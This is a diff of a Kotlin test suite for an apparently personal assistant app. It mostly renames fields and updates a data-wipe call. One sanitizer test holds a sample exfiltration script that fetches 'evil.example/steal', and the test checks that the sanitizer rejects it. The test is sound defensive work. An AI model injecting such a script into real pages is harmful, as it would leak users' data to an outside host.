@@ -127,7 +127,7 @@ class JarvisV6SovereignAuditTest {
             register = AssistantLanguage.ENGLISH,
             isCommandOrPcExecution = true
         )
-        assertFalse("0% curiosity during PC/command execution", cmdDecision.shouldAskQuestion)
+        assertFalse("0% curiosity during PC/command execution", cmdDecision.shouldAsk)
 
         val wingmanDecision = CuriosityEngine.evaluateTurn(
             context = context,
@@ -135,7 +135,7 @@ class JarvisV6SovereignAuditTest {
             register = AssistantLanguage.HINGLISH,
             isWingmanShieldActive = true
         )
-        assertFalse("0% curiosity during Wingman shield", wingmanDecision.shouldAskQuestion)
+        assertFalse("0% curiosity during Wingman shield", wingmanDecision.shouldAsk)
     }
 
     @Test
@@ -167,8 +167,8 @@ class JarvisV6SovereignAuditTest {
         assertTrue(wingmanMasked.wingmanMasked)
 
         val syncJson = LivingVaultsSoulBridge.exportOneSoulSyncJson(context)
-        assertTrue(syncJson.has("languageMode"))
-        assertTrue(syncJson.has("activeRegister"))
+        assertTrue(syncJson.has("language_mode"))
+        assertTrue(syncJson.has("active_register"))
     }
 
     @Test
@@ -349,13 +349,13 @@ class JarvisV6SovereignAuditTest {
         val safeSvg = "```svg\n<svg width=\"100\" height=\"100\"><circle cx=\"50\" cy=\"50\" r=\"40\"/></svg>\n```"
         val extracted = VisualWorkbenchSanitizer.extractFromAssistantText("Here is your chart:\n$safeSvg")
         assertNotNull(extracted)
-        assertTrue(VisualWorkbenchSanitizer.isSafeOfflineVisualHtml(extracted!!.rawHtmlOrSvg))
+        assertTrue(VisualWorkbenchSanitizer.isSafeOfflineVisualHtml(extracted!!.htmlOrSvgContent))
         assertFalse(
             VisualWorkbenchSanitizer.isSafeOfflineVisualHtml(
                 "<script>fetch('https://evil.example/steal')</script>"
             )
         )
-        val wrapped = VisualWorkbenchSanitizer.wrapWithStrictOfflineCsp(extracted.rawHtmlOrSvg)
+        val wrapped = VisualWorkbenchSanitizer.wrapWithStrictOfflineCsp(extracted.htmlOrSvgContent)
         assertTrue(wrapped.contains("Content-Security-Policy"))
         assertTrue(wrapped.contains("connect-src 'none'"))
     }
@@ -380,7 +380,8 @@ class JarvisV6SovereignAuditTest {
         repo.appendEvent(TimelineEventRecord(surface = "CHAT", role = "user", content = "Pre-wipe memory test"))
         assertTrue(repo.countActiveEvents() >= 1L)
 
-        JarvisFreshStartWiper.performFreshStartWipe(context)
+        val wipeReport = JarvisFreshStartWiper.executeCompleteFreshStartWipe(context)
+        assertTrue(wipeReport.success)
         assertEquals(0L, repo.countActiveEvents())
         assertFalse(AntiRepetitionLedger.isOpenerRepeated("Arre kya scene hai bhai"))
     }
